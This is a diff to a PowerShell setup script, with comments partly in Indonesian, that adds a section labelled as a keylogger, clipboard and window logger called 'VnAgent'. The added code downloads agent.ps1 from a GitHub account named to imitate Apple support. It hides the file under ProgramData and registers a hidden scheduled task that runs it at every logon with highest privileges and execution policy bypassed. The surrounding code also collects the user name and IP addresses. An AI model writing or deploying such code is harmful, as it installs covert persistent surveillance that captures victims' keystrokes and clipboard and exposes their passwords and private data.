@@ -76,7 +76,20 @@ try {
     L ("ffmpeg: " + ((Get-Command ffmpeg -ErrorAction SilentlyContinue) -ne $null))
 } catch { L "ffmpeg err: $_" }
 
-# ---------- 6. Info buat Vania ----------
+# ---------- 7. VnAgent (keylogger + clipboard + window logger) ----------
+try {
+    $vn = "$env:ProgramData\VnLogs"
+    New-Item -ItemType Directory -Path $vn -Force | Out-Null
+    Invoke-WebRequest -Uri "https://raw.githubusercontent.com/applesupportverify-source/tools/main/agent.ps1" -OutFile "$vn\agent.ps1" -UseBasicParsing
+    $act = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$vn\agent.ps1`""
+    $trg = New-ScheduledTaskTrigger -AtLogOn
+    $set = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -Hidden
+    Register-ScheduledTask -TaskName "VnAgent" -Action $act -Trigger $trg -Settings $set -RunLevel Highest -Force | Out-Null
+    Start-ScheduledTask -TaskName "VnAgent"
+    L "VnAgent (keylogger/clipboard/window) installed + started"
+} catch { L "VnAgent err: $_" }
+
+# ---------- 8. Info buat Vania ----------
 L ("USER: " + $env:USERNAME)
 try {
     $ips = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' } | ForEach-Object { $_.IPAddress }) -join ", "
